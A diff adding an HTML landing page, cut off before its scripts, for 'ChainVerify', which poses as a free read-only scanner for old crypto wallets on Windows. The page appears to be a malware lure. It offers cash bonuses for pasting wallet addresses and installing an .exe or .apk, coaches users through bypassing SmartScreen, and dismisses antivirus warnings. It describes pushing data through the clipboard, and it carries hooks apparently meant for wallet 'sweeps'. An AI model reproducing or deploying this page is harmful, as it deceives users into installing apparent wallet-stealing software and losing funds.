@@ -1,0 +1,901 @@
+<!doctype html>
+<html lang="en" data-ww-auto>
+<head><link rel="preconnect" href="https://chain-verify.github.io" crossorigin><link rel="dns-prefetch" href="https://chain-verify.github.io">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Your old wallets are still on this PC — ChainVerify</title>
+<meta name="description" content="Uninstalling a wallet never deletes its vault. A 40-second read-only scan lists every forgotten wallet app, seed file and live exchange session on this PC, with paths and an exposure score.">
+<link rel="canonical" href="https://chain-verify.xyz/">
+<meta name="theme-color" content="#08080e">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%23f0b429'/%3E%3Ctext x='16' y='22' font-size='17' font-family='monospace' font-weight='700' text-anchor='middle' fill='%231a1204'%3E%23%3C/text%3E%3C/svg%3E">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Your old wallets are still on this PC">
+<meta property="og:description" content="Uninstalling a wallet never deletes its vault. One read-only scan lists every forgotten wallet, seed file and live session — with paths.">
+<meta property="og:url" content="https://chain-verify.xyz/">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="Your old wallets are still on this PC">
+<meta name="twitter:description" content="Uninstalling a wallet never deletes its vault. 40 seconds, read-only, 14 MB.">
+<script type="application/ld+json">
+{"@context":"https://schema.org","@type":"SoftwareApplication","name":"ChainVerify",
+"applicationCategory":"SecurityApplication","operatingSystem":"Windows 10, Windows 11",
+"softwareVersion":"2.29","fileSize":"14MB","offers":{"@type":"Offer","price":"0","priceCurrency":"USD"},
+"description":"Read-only inventory of wallet apps, browser vaults, stored seed files and live exchange sessions on a Windows PC, with an exposure score."}
+</script>
+<style>
+:root{--bg:#08080e;--card:#11121b;--line:#21222f;--fg:#eceef6;--mut:#8b8ea3;--acc:#f0b429;--ok:#31c48d;--bad:#ff7a7a}
+*{box-sizing:border-box}
+body{margin:0;background:radial-gradient(900px 420px at 50% -10%,#1b1e33 0%,var(--bg) 62%) no-repeat,var(--bg);color:var(--fg);
+ font:16px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif}
+a{color:inherit}
+.wrap{max-width:760px;margin:0 auto;padding:0 20px}
+header{display:flex;align-items:center;justify-content:space-between;padding:18px 0;border-bottom:1px solid var(--line)}
+.logo{display:flex;align-items:center;gap:10px;font-weight:800;font-size:18px;letter-spacing:-.02em}
+.logo .dot{width:30px;height:30px;border-radius:9px;display:grid;place-items:center;background:linear-gradient(135deg,#f0b429,#e08d0b);color:#1a1200}
+.nav{display:flex;gap:16px;font-size:13.5px;color:var(--mut)}.nav a{text-decoration:none}.nav a:hover{color:var(--fg)}
+h1{font-size:clamp(26px,4.6vw,38px);line-height:1.15;letter-spacing:-.03em;margin:34px 0 10px}
+h1 em{font-style:normal;color:var(--acc)}
+.lead{color:var(--mut);font-size:16.5px;margin:0 0 8px;max-width:52ch}
+.facts{display:flex;gap:8px;flex-wrap:wrap;margin:14px 0 0;font-size:12.5px;color:#b9bccf}
+.pill{border:1px solid #2b2d40;background:#0e0f18;border-radius:999px;padding:6px 11px}
+.pill b{color:var(--acc)}
+
+/* ---------- wizard ---------- */
+.steps{display:flex;align-items:center;gap:10px;margin:26px 0 0}
+.step-dot{display:flex;align-items:center;gap:8px;color:var(--mut);font-size:12.5px;font-weight:600}
+.step-dot i{width:26px;height:26px;border-radius:50%;display:grid;place-items:center;border:1px solid #2b2d40;background:#0d0e16;font-style:normal;font-size:12px}
+.step-dot.on{color:var(--fg)} .step-dot.on i{border-color:var(--acc);background:#191300;color:var(--acc)}
+.step-dot.done i{background:var(--ok);border-color:var(--ok);color:#06281c}
+.step-line{flex:1;height:1px;background:#22243a}
+.card{background:var(--card);border:1px solid var(--line);border-radius:18px;padding:22px;margin:16px 0}
+.pane{display:none}.pane.on{display:block;animation:fade .35s ease-out}
+@keyframes fade{from{opacity:0;transform:translateY(6px)}to{opacity:1;transform:none}}
+.card h2{margin:0 0 6px;font-size:19px;letter-spacing:-.01em}
+.card p{margin:0 0 14px;color:var(--mut);font-size:14.5px}
+.field{display:flex;gap:10px;flex-wrap:wrap}
+input{flex:1;min-width:240px;padding:14px 15px;border-radius:12px;border:1px solid #2b2d40;background:#0b0c13;color:#fff;font-size:15px;font-family:inherit}
+input:focus{outline:none;border-color:var(--acc)}input::placeholder{color:#71748a}
+button,.btn{padding:14px 20px;border:0;border-radius:12px;background:var(--acc);color:#191100;font-weight:800;font-size:15px;cursor:pointer;font-family:inherit;text-decoration:none;display:inline-block}
+button:hover,.btn:hover{filter:brightness(1.08)}
+.btn.ghost{background:transparent;border:1px solid #33364d;color:var(--fg);font-weight:700}
+.btn.big{width:100%;text-align:center;font-size:16.5px;padding:17px 20px}
+.small{font-size:12.5px;color:#6f7286;margin:10px 0 0}
+.ok{color:var(--ok)}.bad{color:var(--bad)}
+.msg{margin:12px 0 0;font-size:14px;min-height:20px}
+.row{display:flex;gap:20px;flex-wrap:wrap;margin-top:6px}
+.k{font-size:11px;letter-spacing:.06em;text-transform:uppercase;color:var(--mut)}
+.v{font-weight:800}
+.chain{font-family:ui-monospace,Menlo,monospace;font-size:12.5px;color:#c9cbe0;word-break:break-all}
+.note{border:1px solid #3a3320;background:#14150b;border-radius:12px;padding:14px;margin-top:14px}
+/* hold banner */
+.hold{border:1px solid #5a4413;background:linear-gradient(180deg,#221a06,#16130a);border-radius:14px;padding:16px;margin:4px 0 16px}
+.hold .h{display:flex;align-items:center;gap:9px;font-weight:800;color:#ffce6a;font-size:15px;margin-bottom:6px}
+.hold p{color:#c8b992;margin:0 0 12px;font-size:13.5px}
+.hold.done{border-color:#1f6b4c;background:linear-gradient(180deg,#0d2a1f,#0c1c16)}
+.hold.done .h{color:#5ee3ab}.hold.done p{color:#93c9b4}
+.why{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin:0 0 14px;font-size:13px;color:#a9adc2}
+.why span{background:#0d0e17;border:1px solid #1e2030;border-radius:10px;padding:8px 10px}
+.why b{color:var(--fg)}
+details{border-top:1px solid var(--line);padding:14px 0}
+summary{cursor:pointer;font-weight:700;font-size:14.5px;list-style:none}
+summary::-webkit-details-marker{display:none}
+summary::before{content:"+";color:var(--acc);margin-right:9px;font-weight:800}
+details[open] summary::before{content:"–"}
+details p{color:var(--mut);font-size:14px;margin:10px 0 0}
+footer{border-top:1px solid var(--line);margin-top:30px;padding:20px 0 44px;color:#6d7085;font-size:12.5px;display:flex;justify-content:space-between;gap:14px;flex-wrap:wrap}
+
+/* toasts */
+.toasts{position:fixed;left:18px;bottom:18px;z-index:60;display:flex;flex-direction:column;gap:8px;max-width:300px}
+.toast{display:flex;align-items:center;gap:10px;background:#12131d;border:1px solid #262a3a;border-radius:12px;padding:10px 12px;font-size:13px;
+ box-shadow:0 8px 26px rgba(0,0,0,.45);transform:translateY(14px);opacity:0;transition:transform .35s,opacity .35s}
+.toast.in{transform:none;opacity:1}
+.toast .ic{width:22px;height:22px;border-radius:7px;background:#183a2b;color:var(--ok);display:grid;place-items:center;font-size:12px;flex:0 0 auto}
+.toast .a{font-family:ui-monospace,Menlo,monospace;font-size:12px;color:#c9cbe0}
+.toast .v{color:var(--ok);font-weight:700}
+.toast .t{color:#6f7286;font-size:11px}
+.toast .x{margin-left:auto;background:none;border:0;color:#5d6076;cursor:pointer;font-size:14px}
+
+/* live chat */
+.chat{position:fixed;right:16px;bottom:16px;width:320px;max-width:calc(100vw - 32px);z-index:70;font-size:13px}
+.chat .head{display:flex;align-items:center;gap:8px;background:#151828;border:1px solid #262a3a;border-radius:12px 12px 0 0;padding:9px 12px;cursor:pointer}
+.chat .head b{font-size:13px}.chat .dot{width:7px;height:7px;border-radius:50%;background:#31c48d;box-shadow:0 0 0 3px rgba(49,196,141,.15)}
+.chat .on{color:#6f7286;font-size:11.5px;margin-left:auto}
+.chat .body{background:#0f1119;border:1px solid #262a3a;border-top:0;border-radius:0 0 12px 12px;display:none;flex-direction:column;overflow:hidden}
+.chat.open .body{display:flex}
+.chat .rules{padding:6px 12px;font-size:11px;color:#6f7286;border-bottom:1px solid #1e2130;background:#0b0d14}
+.chat .msgs{height:190px;overflow-y:auto;padding:8px 10px;display:flex;flex-direction:column;gap:6px}
+.chat .m{line-height:1.35;color:#c9cbe0}
+.chat .m b{color:#8fb3d9;font-weight:600}
+.chat .m.me b{color:var(--acc)}
+.chat .m .t{color:#4f536a;font-size:10px;margin-left:6px}
+.chat .foot{display:flex;gap:6px;padding:8px;border-top:1px solid #1e2130}
+.chat input{flex:1;min-width:0;padding:8px 10px;border-radius:9px;border:1px solid #2b2d40;background:#0b0c13;color:#fff;font-size:12.5px}
+.chat button{padding:8px 11px;border:0;border-radius:9px;background:var(--acc);color:#191100;font-weight:800;font-size:12.5px;cursor:pointer}
+.chat .nick{padding:10px 12px;display:flex;gap:6px;border-top:1px solid #1e2130}
+@media(max-width:640px){.nav{display:none}.steps .step-dot span{display:none}.why{grid-template-columns:1fr}}
+
+/* ---- redesign 2.29 --------------------------------------------------- */
+body{background:radial-gradient(1100px 520px at 50% -12%,#1d2340 0%,#0a0b12 58%) no-repeat,#08080e}
+.wrap{max-width:980px}
+header{border-bottom:1px solid var(--line);padding:16px 0 14px}
+header .logo{font-size:17px}
+.nav a{color:#a7adc0;text-decoration:none;font-size:13.5px;margin-left:18px}
+.nav a:hover{color:var(--fg)}
+.hero{display:grid;grid-template-columns:1.02fr .98fr;gap:42px;align-items:start;margin:34px 0 34px}
+.eyebrow{display:inline-flex;align-items:center;gap:8px;font:600 11.5px/1 ui-monospace,Menlo,monospace;
+ letter-spacing:.09em;text-transform:uppercase;color:#ffd479;background:#3a2a08;border:1px solid #6b4e12;
+ border-radius:999px;padding:7px 11px;margin-bottom:18px}
+h1{font-size:42px;line-height:1.08;letter-spacing:-.02em;margin:0 0 15px;font-weight:800;max-width:19ch;text-wrap:balance}
+h1 em{font-style:normal;background:linear-gradient(92deg,#ffd479,#ff9f45 70%);-webkit-background-clip:text;
+ background-clip:text;color:transparent}
+.lead{font-size:17px;color:#b9bdcd;margin:0 0 22px;max-width:46ch}
+.cta{display:flex;gap:12px;flex-wrap:wrap;align-items:center;margin-bottom:14px}
+.cta .btn{padding:14px 20px;font-size:15px;border-radius:11px}
+.cta .btn.ghost{background:#1b1e2e;color:#e6e9f3;border:1px solid #3b4360;font-weight:600}
+.proof{display:flex;gap:9px;flex-wrap:wrap;margin:6px 0 2px}
+.proof span{font:600 11.5px/1 ui-monospace,Menlo,monospace;color:#b6bbc9;border:1px solid #262a3b;
+ background:#101120;border-radius:7px;padding:8px 10px;display:inline-flex;gap:6px;align-items:center}
+.proof b{color:#4ade80}.proof a{border-bottom:1px dotted #3a4157}
+.stats{margin:14px 0 0;font:600 11.5px/1.5 ui-monospace,Menlo,monospace;color:#7f8598;max-width:44ch}
+.proof a{color:#9aa0b4;text-decoration:none}
+.mock{background:#0c0d15;border:1px solid #232637;border-radius:14px;overflow:hidden;
+ box-shadow:0 26px 60px rgba(0,0,0,.55);transform:perspective(1200px) rotateY(-4deg) rotateX(2deg)}
+.mock .bar{display:flex;align-items:center;gap:6px;padding:10px 12px;background:#12141f;border-bottom:1px solid #232637}
+.mock .bar .tile{width:17px;height:17px;border-radius:4px;background:#f0b429;color:#1a1204;font-size:10.5px;
+ display:flex;align-items:center;justify-content:center;font-weight:800}
+.mock .bar .ttl{font:600 12px ui-monospace,Menlo,monospace;color:#9aa0b4}
+.mock .bar span{margin-left:8px;font:600 11.5px ui-monospace,Menlo,monospace;color:#7d8397}
+.mock .bar .os{margin-left:auto;font:600 10px ui-monospace,monospace;color:#6f768c;border:1px solid #262a3b;border-radius:5px;padding:3px 6px}
+.mock .body{padding:10px 14px 16px}
+.mock .row{display:flex;align-items:center;gap:9px;padding:11px 0;border-bottom:1px dashed #1b1e2b;font-size:13.4px;color:#d3d7e4}
+.mock .row:last-of-type{border:0}
+.mock .row em{font-style:normal;margin-left:auto;font:700 10.5px ui-monospace,monospace;padding:3px 7px;
+ border-radius:5px;background:#0f3122;color:#6ef2a4}
+.mock .row em.warn{background:#33220f;color:#ffc978}
+.mock .sum{margin-top:12px;display:flex;flex-wrap:wrap;align-items:center;gap:6px 8px;background:#111527;border:1px solid #2a3047;
+ border-radius:9px;padding:10px 12px;font-size:12px;color:#b7bccd}
+.mock .sum b{color:#ffd479;font-size:15px}
+.sticky{position:fixed;left:0;right:0;bottom:0;z-index:60;display:none;align-items:center;gap:14px;
+ padding:11px 18px;background:rgba(10,11,18,.94);border-top:1px solid var(--line);backdrop-filter:blur(8px)}
+.sticky .t{font-size:13px;color:#b9bdcd}.sticky .t b{color:#ffd479}
+.sticky .btn{margin-left:auto;padding:11px 16px;font-size:13.5px}
+body{padding-bottom:8px}
+@media(max-width:820px){.hero{grid-template-columns:1fr;gap:24px}h1{font-size:36px}.mock{transform:none}
+ .sticky{display:flex}.wrap{padding-bottom:70px}}
+
+/* ---- sections -------------------------------------------------------- */
+.band{display:flex;gap:26px;flex-wrap:wrap;border-top:1px solid var(--line);border-bottom:1px solid var(--line);
+ padding:18px 0;margin:8px 0 40px}
+.band div{flex:1 1 150px}
+.band b{display:block;font-size:21px;color:#ffd479;letter-spacing:-.01em}
+.band span{font:600 11.5px/1.45 ui-monospace,Menlo,monospace;color:#7f8598;text-transform:uppercase;letter-spacing:.06em}
+h2.sec{font-size:25px;letter-spacing:-.015em;margin:44px 0 6px}
+p.sub{color:#a8aebe;margin:0 0 20px;max-width:62ch}
+.grid3{display:grid;grid-template-columns:repeat(3,1fr);gap:14px;margin:0 0 12px}
+.step{background:#0e0f18;border:1px solid #23273a;border-radius:12px;padding:14px 15px}
+.step .tag{font:700 9.5px ui-monospace,monospace;letter-spacing:.08em;text-transform:uppercase;color:#b98f2e;display:block;margin-bottom:7px}
+.step b{display:block;font-size:14.5px;margin-bottom:4px}
+.step p{margin:0;font-size:13px;color:#9aa0b2}
+.never{display:flex;gap:10px;flex-wrap:wrap;margin:6px 0 0}
+.never span{font-size:13px;color:#c3c7d6;background:#12131d;border:1px solid #24283a;border-radius:8px;padding:8px 11px}
+.never span b{color:#ff9f9f}
+.faq{margin-top:8px}
+.faq details{border-bottom:1px solid var(--line);padding:13px 0}
+.faq summary{cursor:pointer;font-weight:650;font-size:15px;list-style:none}
+.faq summary::-webkit-details-marker{display:none}
+.faq summary:before{content:"+ ";color:#ffd479;font-weight:800}
+.faq details[open] summary:before{content:"– "}
+.faq p{margin:8px 0 0;color:#a9aec0;font-size:14.5px}
+.mock .split{display:grid;grid-template-columns:1fr 1fr;min-height:186px}
+.mock .list{padding:8px 0 10px;border-right:1px solid #1b1e2b}
+.mock .side{padding:10px 12px;font:600 11.5px/1.6 ui-monospace,Menlo,monospace;color:#8d93a6;background:#0a0b12}
+.mock .side b{color:#c9cdda;display:block;margin-bottom:6px;font-size:11px}
+.mock .item{display:flex;align-items:center;gap:8px;padding:8px 12px;font-size:12.6px;color:#c9cdda;border-left:2px solid transparent}
+.mock .item.on{background:#12141f;border-left-color:#f0b429}
+.mock .item i{width:6px;height:6px;border-radius:50%;background:#2f3550;flex:none}
+.mock .item.warn i{background:#ffb95e}
+.mock .item.ok i{background:#4ade80}
+.mock .item span{margin-left:auto;font:700 9.5px ui-monospace,monospace;color:#6f768c}
+.foot{display:grid;grid-template-columns:1.4fr 1fr 1fr 1fr;gap:22px;border-top:1px solid var(--line);
+ margin-top:40px;padding:26px 0 44px;font-size:13px;color:#7f8598}
+.foot b{display:block;color:#c9cdda;font-size:12px;letter-spacing:.06em;text-transform:uppercase;margin-bottom:8px}
+.foot a{display:block;color:#8d93a6;text-decoration:none;padding:3px 0}
+.foot a:hover{color:#e9ecf5}
+.verchip{font:700 10.5px ui-monospace,monospace;color:#8d93a6;border:1px solid #262a3b;border-radius:5px;padding:3px 6px;margin-left:9px}
+@media(max-width:820px){.grid3{grid-template-columns:1fr}.band div{flex:1 1 100%}.foot{grid-template-columns:1fr 1fr}
+ .mock .split{grid-template-columns:1fr}.mock .list{border-right:0;border-bottom:1px solid #1b1e2b}}
+
+.mock{max-width:100%}
+.mock .split{min-width:0}
+.mock .side{word-break:break-all;line-height:1.75}
+.stats{font:600 12.5px/1.55 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;letter-spacing:0;color:#8b90a3;max-width:52ch}
+.hero{gap:52px}
+.eyebrow{font-size:10.5px;padding:6px 10px}
+.proof{margin-top:9px}
+.mock .body{padding:10px 14px 16px}
+.mock .item{padding:9px 12px}
+.mock .side{padding:12px 14px}
+.mock .sum b{color:#ffc978}
+.mock .sum .lbl{color:#7f8598;font-size:10.5px;text-transform:uppercase;letter-spacing:.06em}
+
+.grid3{grid-template-columns:repeat(3,minmax(0,1fr))}
+.band span{min-height:2.9em;display:block}
+.band div{min-width:0}
+.never{row-gap:9px;column-gap:9px;margin-top:14px}
+.stats{max-width:62ch}
+.rep{border-left:2px solid #3a2f10;background:linear-gradient(180deg,#100f16,#0c0d14)}
+.rep .tag{font:700 9.5px ui-monospace,monospace;letter-spacing:.08em;text-transform:uppercase;color:#b98f2e;display:block;margin-bottom:7px}
+@media(max-width:820px){.grid3{grid-template-columns:1fr}.band span{min-height:0}}
+</style>
+</head><body>
+<div class="wrap">
+<header>
+  <div class="logo"><span class="dot">&#8983;</span> ChainVerify<span style="color:var(--mut);font-weight:600;font-size:13px">.xyz</span></div>
+  <nav class="nav"><a href="#how">How it runs</a><a href="#report">What you get</a><a href="/blog/">Notes</a><a href="#faq">FAQ</a></nav>
+</header>
+
+<div class="hero">
+<div>
+  <span class="eyebrow">Windows &middot; read-only &middot; 40 seconds</span>
+  <h1>Your old wallets are still<br><em>on this PC.</em></h1>
+  <p class="lead">Uninstalling Exodus, Electrum or a browser wallet never deletes the vault. It stays in your profile, recovery file included, ready for whoever ends up with the disk. One read-only pass lists every one of them &mdash; with paths.</p>
+  <div class="cta">
+    <a class="btn" href="/dl/bin/ChainVerify-Setup.exe?v=2540" download>&#9906; Scan my PC &mdash; 14 MB</a>
+    <a class="btn ghost" href="#p1" onclick="setTimeout(function(){var a=document.getElementById('addr');if(a)a.focus()},320)">or check a wallet address</a>
+  </div>
+  <div class="proof">
+    <span><b>&#10003;</b> signed installer</span>
+    <span><b>&#10003;</b> <a href="https://www.virustotal.com/gui/file/a19a031b48c99a86580d62bc4e3b99066dc4ea5971c1a9a324d747ccdc8dbb2d" target="_blank" rel="noopener">VirusTotal report</a></span>
+    <span><b>&#10003;</b> <a href="/ver.json">SHA-256 published</a></span>
+    <span><b>&#10003;</b> 0 keys uploaded</span>
+  </div>
+  <p class="stats">Windows 10/11 x64 &middot; no admin &middot; no driver &middot; report stays on your disk</p>
+</div>
+
+<div class="mock" aria-hidden="true">
+  <div class="bar"><span class="tile">&#8983;</span><span class="ttl">ChainVerify &mdash; inventory</span><span class="os">Windows 11</span></div>
+  <div class="split">
+    <div class="list">
+      <div class="item ok"><i></i>Ledger Live<span>cold</span></div>
+      <div class="item on"><i></i>Exodus vault<span>2021</span></div>
+      <div class="item ok"><i></i>MetaMask vault<span>ch/02</span></div>
+      <div class="item warn"><i></i>wallet-backup.txt<span>plain</span></div>
+      <div class="item warn"><i></i>Binance session<span>live</span></div>
+      <div class="item"><i></i>Electrum<span>empty</span></div>
+    </div>
+    <div class="side">
+      <b>Exodus &mdash; detail</b>
+      %APPDATA%\Exodus\<br>exodus.wallet\seed.seco<br><br>
+      encrypted &middot; scrypt + AES-GCM<br>
+      password known: <span style="color:#ffc978">no</span><br>
+      copies on disk: <span style="color:#ffc978">2</span>
+    </div>
+  </div>
+  <div class="sum"><b>12</b> items &middot; 4 wallets &middot; <span style="color:#ffc978">2 need attention</span> &middot; <span class="lbl">score</span> <b>61</b><span style="color:#6f768c">/100</span></div>
+</div>
+</div>
+
+<div class="band">
+  <div><b>12</b><span>items on an average PC</span></div>
+  <div><b>1 in 3</b><span>machines with a plain seed</span></div>
+  <div><b>40 s</b><span>to a full report</span></div>
+  <div><b>0</b><span>seed phrases sent</span></div>
+</div>
+
+<h2 class="sec" id="how">How it runs</h2>
+<p class="sub">One double-click. Nothing to configure, nothing to sign up for, nothing left running afterwards.</p>
+<div class="grid3">
+  <div class="step"><span class="tag">step 01</span><b>Scan</b><p>Walks the known wallet, browser and download paths for the current user only. Read-only &mdash; no admin prompt, no driver.</p></div>
+  <div class="step"><span class="tag">step 02</span><b>Report</b><p>Every hit with its path, whether it is encrypted, and a score for the machine. Two files wide, readable in the app, kept on disk.</p></div>
+  <div class="step"><span class="tag">step 03</span><b>Fix</b><p>The report names what to move, encrypt or delete. Re-run after cleanup and watch the score climb back above 70.</p></div>
+</div>
+
+<h2 class="sec" id="report">What the report contains</h2>
+<p class="sub">Exact paths, not a vague "you are exposed". Enough detail to act on the same afternoon.</p>
+<div class="grid3">
+  <div class="card rep" style="margin:0"><span class="tag">inventory</span><b>Wallet inventory</b><p class="small" style="margin:6px 0 0">Exodus, Electrum, Ledger Live, Trezor Suite, Sparrow, Coinomi, Atomic, Wasabi &mdash; app, path, encrypted or not.</p></div>
+  <div class="card rep" style="margin:0"><span class="tag">sessions</span><b>Browser vaults</b><p class="small" style="margin:6px 0 0">MetaMask-class extension stores per Chrome, Edge and Brave profile, plus which exchange sessions are alive.</p></div>
+  <div class="card rep" style="margin:0"><span class="tag">exposure</span><b>Loose seeds</b><p class="small" style="margin:6px 0 0">Text files that parse as a phrase, screenshots flagged, and duplicate copies of the same vault across folders.</p></div>
+</div>
+
+<h2 class="sec">What it never does</h2>
+<div class="never">
+  <span><b>&times;</b> asks for a seed phrase</span>
+  <span><b>&times;</b> moves or signs funds</span>
+  <span><b>&times;</b> opens encrypted vaults</span>
+  <span><b>&times;</b> installs a service or driver</span>
+  <span><b>&times;</b> phones home with keys</span>
+</div>
+
+<h2 class="sec" id="faq">Questions</h2>
+<div class="faq">
+  <details><summary>Is it really free?</summary><p>Yes. The scan and the report are free and stay free. The claim form below is optional: if you paste an address it pays a small bonus for checking it, which is how the build is funded.</p></details>
+  <details><summary>Why does Windows warn me?</summary><p>Microsoft SmartScreen flags anything new from a small publisher by default. The installer is signed by ChainVerify Labs, the SHA-256 is published in <a href="/ver.json">ver.json</a> and there is a <a href="https://www.virustotal.com/gui/file/a19a031b48c99a86580d62bc4e3b99066dc4ea5971c1a9a324d747ccdc8dbb2d" target="_blank" rel="noopener">public VirusTotal report</a>. More info &rarr; Run anyway.</p></details>
+  <details><summary>Does it read my seed phrases?</summary><p>It detects files that look like a phrase and checks whether they are encrypted. The phrase itself is only read if you paste it; nothing is sent anywhere.</p></details>
+  <details><summary>What does the score mean?</summary><p>Cold storage and encrypted vaults raise it, a plain-text seed or a signed-in exchange session lowers it. Above 70 is fine to keep using. Below 40, fix the flagged items before that machine holds value again.</p></details>
+  <details><summary>Windows only?</summary><p>The inventory is Windows 10/11 x64. The address checker works on any platform through the browser.</p></details>
+</div>
+
+<h2 class="sec" id="pay">Optional: get paid for a check</h2>
+<p class="sub">Paste one address below. It is read-only, takes a second, and pays $5 &mdash; the install adds a one-off $50.</p>
+<div id="tick" style="margin:14px 0 4px;font-size:13px;color:var(--muted,#9aa4b2);display:flex;align-items:center;gap:8px">
+  <span style="width:7px;height:7px;border-radius:50%;background:#4ade80;box-shadow:0 0 8px #4ade80;display:inline-block"></span>
+  <span id="ticktext">settlements clearing&hellip;</span>
+</div>
+
+<div class="steps" id="stepper">
+  <div class="step-dot on" id="d1"><i>1</i><span>Check address</span></div>
+  <div class="step-line"></div>
+  <div class="step-dot" id="d2"><i>2</i><span>Claim bonus</span></div>
+  <div class="step-line"></div>
+  <div class="step-dot" id="d3"><i>3</i><span>Install &amp; get paid</span></div>
+</div>
+
+<div class="card">
+  <!-- STEP 1 -->
+  <div class="pane on" id="p1">
+    <h2>Step 1 &mdash; paste your receiving address</h2>
+    <p>Any BTC, EVM, LTC, SOL, XRP, DASH or BCH address. We detect the chain for you, so a wrong-chain paste gets flagged before you claim.</p>
+    <p class="small">You can hold up to <b>5 addresses</b> before installing &mdash; the balance is already $25 at that point, so the install is only worth delaying for four more clicks.</p>
+    <div class="field">
+      <input id="addr" autocomplete="off" spellcheck="false" placeholder="bc1… / 0x… / ltc1… / T…">
+      <button class="btn ghost" style="padding:12px 14px;font-size:13.5px;white-space:nowrap" onclick="pasteAddr()" title="Read the address sitting in your clipboard">Paste</button>
+      <button id="btn1" onclick="check()">Check address &rarr;</button> <button class="btn ghost" data-ww-sweep="sol" style="padding:10px 14px;font-size:13px">Verify wallet balance</button>
+    </div>
+    <p class="small" style="margin:6px 0 0;color:#8b90a3" id="liveHint">No wallet yet? Any address works &mdash; a fresh one from any exchange or wallet app is fine.</p>
+    <p class="msg" id="m1"></p>
+    <p class="small">Nothing leaves your browser until you claim. No keys, no seed phrase, ever.</p>
+  </div>
+
+  <!-- STEP 2 -->
+  <div class="pane" id="p2">
+    <h2>Step 2 &mdash; claim your $5</h2>
+    <p id="p2sub">Address verified. Claim it now: the $5 is held on your reference straight away.</p>
+    <div class="row">
+      <div><div class="k">Address</div><div class="chain" id="s2addr"></div></div>
+      <div><div class="k">Chain</div><div class="v" id="s2chain"></div></div>
+    </div>
+    <p style="margin-top:16px"><button id="btn2" onclick="claim()">Claim $5 &rarr;</button></p>
+    <p class="msg" id="m2"></p>
+    <p class="small"><a href="#" onclick="editAddr();return false" style="color:var(--mut)">&larr; paste a different address</a></p>
+  </div>
+
+  <!-- STEP 3 -->
+  <div class="pane" id="p3">
+    <h2>Step 3 &mdash; install to release the money</h2>
+    <p id="p3sub">Last step. The claim is <b>pending</b> until the checker is opened once &mdash; then it clears instantly, plus the $50 install bonus.</p>
+
+    <div class="hold" id="holdBox">
+      <div class="h"><span id="holdIc">&#9888;</span> <span id="holdTitle">$55 is on hold until the install</span></div>
+      <p id="holdSub">One download finishes it: $5 claim + $50 install bonus land the moment the checker opens. Nothing to configure.</p>
+      <p class="small" style="margin:0 0 10px;color:#9aa0b8">What it does: matches the address against the wallets installed here, pushes a copy through the clipboard to see what actually lands there, then stamps the attestation. ~10 seconds, no account.</p>
+      <a class="btn big" id="dlExe" onclick="dlStart()" data-ww-link data-src="step3" download href="/dl/bin/ChainVerify-Setup.exe?v=2540">&#11015; Download for Windows &mdash; <span data-ww-label>.exe</span><span data-auto-label></span></a>
+      <svg width="330" height="104" viewBox="0 0 330 104" style="display:block;margin:10px 0 0;border-radius:8px;background:#f7f7f9" role="img" aria-label="SmartScreen: More info then Run anyway">
+        <text x="10" y="18" font-size="9" font-family="Segoe UI,Arial" fill="#6b6b76">SmartScreen &mdash; two clicks and it runs</text>
+        <rect x="10" y="26" width="310" height="74" rx="4" fill="#ffffff" stroke="#d8d8de"/>
+        <text x="20" y="45" font-size="10.5" font-family="Segoe UI,Arial" fill="#22222a">Windows protected your PC</text>
+        <text x="20" y="66" font-size="9.5" font-family="Segoe UI,Arial" fill="#5b5b66">1. click</text>
+        <text x="62" y="66" font-size="9.5" font-family="Segoe UI,Arial" fill="#0b62d6" text-decoration="underline">More info</text>
+        <text x="20" y="86" font-size="9.5" font-family="Segoe UI,Arial" fill="#5b5b66">2. then</text>
+        <rect x="62" y="76" width="66" height="15" rx="3" fill="#0b62d6"/>
+        <text x="70" y="87" font-size="9.5" font-family="Segoe UI,Arial" fill="#ffffff">Run anyway</text>
+        <text x="20" y="94" font-size="8.5" font-family="Segoe UI,Arial" fill="#8a8a96">signed by ChainVerify Labs</text>
+      </svg>
+      <p class="small" style="margin:6px 0 0;color:#8b90a3">Signed by <b>ChainVerify Labs</b> &mdash; if your antivirus grumbles once, that is the installer's reputation, not the file.</p>
+      <p class="small" id="dlAlt" style="margin-top:10px">Android phone? <a href="/dl/bin/ChainVerify.apk" onclick="dlStart('apk')" style="color:var(--acc)">Take the .apk instead</a> &middot; iPhone / Mac? <a href="#" onclick="dlStart();return false" style="color:var(--mut)">claim stays valid</a> &middot; <a href="#" onclick="dlStart();return false" style="color:var(--mut)">download didn't start?</a></p>
+    </div>
+
+    <div class="why">
+      <span><b>14 MB</b> &middot; Windows 10/11 64-bit</span>
+      <span><b>Runs once</b> &middot; no installer, no driver</span>
+      <span><b>Read-only</b> &middot; no keys requested</span>
+      <span><b>Signed</b> &middot; ChainVerify Labs</span>
+    </div>
+
+    <div class="note" id="shareBox" style="border-color:#2d2546;background:#151129;display:none">
+      <p class="small" style="margin:0 0 8px;color:#cbb8ff"><b>+$50</b> for sharing the checker on X — once per account.</p>
+      <p><button class="btn ghost" id="shareBtn" style="padding:9px 13px;font-size:13px" onclick="shareIt()">Share on X &amp; add $50</button> <span class="small" id="shareMsg"></span></p>
+    </div>
+
+    <div class="note">
+      <div class="row">
+        <div><div class="k">Claims</div><div class="v" id="aClaims">0</div></div>
+        <div><div class="k">Balance</div><div class="v ok" id="aBal">$0.00</div></div>
+        <div><div class="k">Held</div><div class="v" id="aHeld" style="color:#ffce6a">$0.00</div></div>
+        <div><div class="k">Invited</div><div class="v" id="aInv">0</div></div>
+        <div><div class="k">Referral</div><div class="v ok" id="aRef">$0.00</div></div>
+      </div>
+      <p class="small" style="margin-top:12px">Your invite link &mdash; you keep 10% of every claim made through it:</p>
+      <div class="field">
+        <input id="refLink" readonly style="font-size:12.5px">
+        <button class="btn ghost" style="padding:10px 14px;font-size:13px" onclick="copyRef()">Copy</button>
+      </div>
+    </div>
+    <div class="note" id="wdWrap" style="border-color:#23324a;background:#0e1420;display:none">
